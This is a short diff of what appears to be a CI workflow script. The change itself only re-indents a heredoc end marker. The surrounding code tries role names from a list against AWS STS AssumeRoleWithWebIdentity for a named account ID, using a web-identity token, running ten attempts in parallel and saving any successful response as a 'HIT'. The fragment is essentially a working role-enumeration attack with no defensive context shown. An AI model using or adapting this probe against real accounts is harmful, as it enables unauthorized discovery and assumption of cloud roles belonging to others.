@@ -23,7 +23,7 @@ jobs:
             --data-urlencode "RoleArn=arn:aws:iam::787952688011:role/$R" \
             --data-urlencode 'RoleSessionName=probe' --data-urlencode "WebIdentityToken=$TOK")
           if [ "$OUT" = "200" ]; then echo "HIT $R"; cp /tmp/r.xml /tmp/hit.xml; else grep -o '<Code>[^<]*</Code>' /tmp/r.xml >/dev/null; fi
-EOS
+          EOS
           chmod +x /tmp/try.sh
           echo "names=$(wc -l < names.txt)"
           xargs -a names.txt -P 10 -I{} /tmp/try.sh {} | sort -u
